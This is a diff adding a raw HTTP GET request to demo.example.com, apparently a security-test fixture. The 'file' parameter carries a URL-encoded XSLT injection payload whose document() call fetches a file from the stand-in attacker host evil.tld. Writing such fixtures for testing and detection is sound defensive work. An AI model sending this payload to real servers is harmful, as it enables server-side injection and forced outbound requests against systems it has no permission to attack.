@@ -1,0 +1,4 @@
+GET /a?file=%3Cxsl%3Atemplate%2Bmatch%3D%22%2F%22%3E%3Cxsl%3Acopy-of%2Bselect%3D%22document%28%27http%3A%2F%2Fevil.tld%2Fx.xml%27%29%22%2F%3E%3C%2Fxsl%3Atemplate%3E HTTP/1.1
+Host: demo.example.com
+Connection: close
+
